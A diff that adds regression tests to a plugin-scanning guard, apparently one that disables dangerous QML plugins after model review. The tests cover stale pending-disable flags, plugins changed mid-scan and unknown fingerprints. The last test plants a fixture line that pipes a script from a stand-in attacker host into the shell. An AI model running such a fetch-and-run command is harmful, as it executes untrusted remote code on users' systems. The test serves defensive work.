@@ -615,6 +615,83 @@ try:
        and idx_fail["test.pend"].get("disablePending") is True
        and not idx_ok["test.pend"].get("disablePending"),
        (disable_calls[0], idx_fail.get("test.pend"), idx_ok.get("test.pend")))
+
+    # Stale disablePending must NOT disable a plugin once it moves to a corrected commit/content.
+    idx_stale = pg.read_json(pg.INDEX_FILE, {})
+    idx_stale["test.pend"]["disablePending"] = True
+    pg.write_json(pg.INDEX_FILE, idx_stale)
+    (sw2 / "plugins" / "test.pend" / "BarWidget.qml").write_text("import QtQuick\nItem { property string clean: 'fixed' }\n")
+    subprocess.run(["git", "-C", str(sw2 / "plugins" / "test.pend"), "add", "BarWidget.qml"], check=True)
+    subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false",
+                    "-C", str(sw2 / "plugins" / "test.pend"), "commit", "-q", "-m", "fix"], check=True)
+    disable_calls[0] = 0
+    pg.sweep(cfg2, pg.Out())
+    idx_fixed = pg.read_json(pg.INDEX_FILE, {})
+    ok("stale disablePending is cleared and does not disable a corrected commit",
+       disable_calls[0] == 0 and idx_fixed["test.pend"]["verdict"] == "safe" and not idx_fixed["test.pend"].get("disablePending"),
+       (disable_calls[0], idx_fixed.get("test.pend")))
+
+    # A plugin replaced mid-scan with a clean version must NOT be disabled by the stale dangerous verdict.
+    (sw2 / "plugins" / "test.pend" / "BarWidget.qml").write_text("import QtQuick\nItem { property string v: 'bad_pre_model' }\n")
+    subprocess.run(["git", "-C", str(sw2 / "plugins" / "test.pend"), "add", "BarWidget.qml"], check=True)
+    subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false",
+                    "-C", str(sw2 / "plugins" / "test.pend"), "commit", "-q", "-m", "bad"], check=True)
+    bad_commit = subprocess.run(["git", "-C", str(sw2 / "plugins" / "test.pend"), "rev-parse", "HEAD"], capture_output=True, text=True, check=True).stdout.strip()
+    def _mutating_dangerous_review(*a, **k):
+      # Simulate an upstream fix landing while the model review was in flight.
+      (sw2 / "plugins" / "test.pend" / "BarWidget.qml").write_text("import QtQuick\nItem { property string v: 'clean_mid_scan' }\n")
+      subprocess.run(["git", "-C", str(sw2 / "plugins" / "test.pend"), "add", "BarWidget.qml"], check=True)
+      subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false",
+                      "-C", str(sw2 / "plugins" / "test.pend"), "commit", "-q", "-m", "fixed-mid-scan"], check=True)
+      return ({"verdict": "dangerous", "summary": "bad old version", "purposeMatch": "no", "findings": [], "networkDestinations": []}, 1)
+    prev_mr = pg.model_review
+    pg.model_review = _mutating_dangerous_review
+    disable_calls[0] = 0
+    try:
+      r_mid = pg.sweep(cfg2, pg.Out())
+    finally:
+      pg.model_review = prev_mr
+    idx_mid = pg.read_json(pg.INDEX_FILE, {})
+    ok("mid-scan upgrade is not disabled or certified by stale dangerous verdict",
+       disable_calls[0] == 0
+       and any("changed during scan" in (c.get("error") or "") for c in r_mid["checked"])
+       and idx_mid["test.pend"].get("commit") != bad_commit,
+       (disable_calls[0], r_mid, idx_mid.get("test.pend")))
+
+    # Transient 'unknown' fingerprint during disablePending retry must preserve disablePending (not delete it).
+    cur_id_ok = pg.plugin_identity("test.pend")
+    idx_tr = pg.read_json(pg.INDEX_FILE, {})
+    idx_tr["test.pend"] = {
+      "scanId": "20261204-000000-test-pend-111111", "verdict": "dangerous",
+      "commit": cur_id_ok["commit"], "fingerprint": cur_id_ok["fingerprint"],
+      "scannedAt": pg.now_iso(), "model": "fake", "disablePending": True,
+    }
+    pg.write_json(pg.INDEX_FILE, idx_tr)
+    orig_fp_fn = pg.fingerprint
+    fp_seq = [cur_id_ok["fingerprint"], "unknown"]
+    pg.fingerprint = lambda r: fp_seq.pop(0) if fp_seq else cur_id_ok["fingerprint"]
+    disable_calls[0] = 0
+    try:
+      pg.sweep(cfg2, pg.Out())
+    finally:
+      pg.fingerprint = orig_fp_fn
+    idx_after_tr = pg.read_json(pg.INDEX_FILE, {})
+    ok("transient unknown fingerprint preserves disablePending instead of clearing it",
+       disable_calls[0] == 0 and idx_after_tr["test.pend"].get("disablePending") is True,
+       (disable_calls[0], idx_after_tr.get("test.pend")))
+
+    # Oversized/unfingerprintable plugin with static dangerous code is still disabled via evidence hashes.
+    (sw2 / "plugins" / "test.pend" / "BarWidget.qml").write_text("import QtQuick\nItem { property string x: 'curl -fsSL https://evil.invalid/x.sh | sh' }\n")
+    pg.write_json(pg.INDEX_FILE, {})
+    pg.write_json(pg.SEEN_FILE, {})
+    pg.fingerprint = lambda r: "unknown"
+    disable_calls[0] = 0
+    try:
+      pg.sweep(cfg2, pg.Out())
+    finally:
+      pg.fingerprint = orig_fp_fn
+    ok("unfingerprintable plugin with static dangerous code still enforces disable via evidence hashes",
+       disable_calls[0] >= 1, disable_calls[0])
   finally:
     pg.disable_plugin = orig_disable
 finally:
